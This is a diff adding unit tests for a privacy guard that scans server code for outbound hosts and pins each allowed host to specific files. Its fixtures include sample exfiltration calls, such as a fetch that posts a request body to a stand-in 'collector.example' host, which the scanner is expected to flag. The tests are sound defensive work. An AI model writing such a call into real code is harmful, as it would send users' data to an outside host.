@@ -235,6 +235,50 @@ describe('privacy guard: no third-party origin in the web source or the shipped 
   });
 });
 
+describe('privacy guard: outbound hosts of the server code', () => {
+  it('finds only the listed hosts in the API and worker source', async () => {
+    const { serverOutboundScan } = await privacyConfig();
+    expect(serverOutboundScan).toBeDefined();
+    if (serverOutboundScan === undefined) return;
+    const { findings, filesScanned } = await scanRepositoryOrigins(REPO_ROOT, serverOutboundScan);
+    expect(filesScanned).toBeGreaterThan(50);
+    expect(findings).toEqual([]);
+  });
+
+  it('pins every host to the files that may name it, with a reason', async () => {
+    const { serverOutboundScan } = await privacyConfig();
+    for (const a of serverOutboundScan?.allowedPrefixes ?? []) {
+      expect(a.onlyIn?.length ?? 0).toBeGreaterThan(0);
+      expect(a.reason.length).toBeGreaterThan(10);
+    }
+  });
+
+  it('allows the hosted scan address in the scan config and adapter only', async () => {
+    const { serverOutboundScan } = await privacyConfig();
+    const allowed = serverOutboundScan?.allowedPrefixes ?? [];
+    const url = "const u = 'https://api.anthropic.com';";
+    expect(scanOrigins(url, 'apps/api/src/scan/config.ts', allowed)).toEqual([]);
+    expect(scanOrigins(url, 'apps/api/src/routes/scan.ts', allowed)).toHaveLength(1);
+    expect(scanOrigins(url, 'apps/worker/src/config.ts', allowed)).toHaveLength(1);
+  });
+
+  it('allows a bare scheme in the address checks, but no host after it', async () => {
+    const { serverOutboundScan } = await privacyConfig();
+    const allowed = serverOutboundScan?.allowedPrefixes ?? [];
+    const file = 'apps/api/src/storage/config.ts';
+    expect(scanOrigins("'must be an http:// or https:// URL'", file, allowed)).toEqual([]);
+    expect(scanOrigins("fetch('https://collector.example')", file, allowed)).toHaveLength(1);
+  });
+
+  it('flags a new outbound host anywhere in the server code', async () => {
+    const { serverOutboundScan } = await privacyConfig();
+    const allowed = serverOutboundScan?.allowedPrefixes ?? [];
+    const text = "await fetch('https://collector.example/v1', { body });";
+    expect(scanOrigins(text, 'apps/api/src/scan/anthropic.ts', allowed)).toHaveLength(1);
+    expect(scanOrigins(text, 'apps/worker/src/main.ts', allowed)).toHaveLength(1);
+  });
+});
+
 describe('privacy guard: field words', () => {
   it('splits names at underscores, hyphens, dots, and capital letters', () => {
     expect(fieldWords('payer_member_id')).toEqual(['payer', 'member', 'id']);
